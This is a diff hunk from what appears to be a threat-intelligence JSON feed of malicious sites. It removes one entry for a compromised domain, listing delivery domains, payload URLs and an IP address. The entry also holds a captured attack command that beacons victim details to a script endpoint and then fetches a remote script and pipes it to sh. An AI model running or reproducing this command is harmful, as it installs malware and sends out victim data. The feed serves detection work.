@@ -5401,32 +5401,5 @@
     ],
     "ReportId": "cmxmg535k03n60oml12c13bl8",
     "ScannedAt": "2026-12-13T22:59:54.008000+00:00"
-  },
-  {
-    "UrlDomain": "aeonafrica.co.za",
-    "DeliveryUrl": [
-      "cloflare-codes.beer",
-      "script.google.com",
-      "ter.megerebete.click",
-      "script-six-tawny.vercel.app",
-      "2faeonafrica.co.za"
-    ],
-    "PayloadUrl": [
-      "https://script-six-tawny.vercel.app/lin",
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://script-six-tawny.vercel.app/win",
-      "https://script-six-tawny.vercel.app/mac"
-    ],
-    "IP": [
-      "41.203.18.3"
-    ],
-    "Related": [],
-    "Payload": "curl -sL -d \"id=83f03091-e3ec-4cb4-b7f3-75d5992742c9&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Faeonafrica.co.za%2F&os=Linux%20x86_64&lastVisitAt=2026-12-13T18%3A29%3A22.945Z&lastShellAt=2026-12-13T18%3A29%3A22.945Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
-    "ResolvedDownloadUrl": [
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://script-six-tawny.vercel.app/lin"
-    ],
-    "ReportId": "cmxm6i8zh01ax0omlchen9zf4",
-    "ScannedAt": "2026-12-13T18:30:12.050000+00:00"
   }
 ]
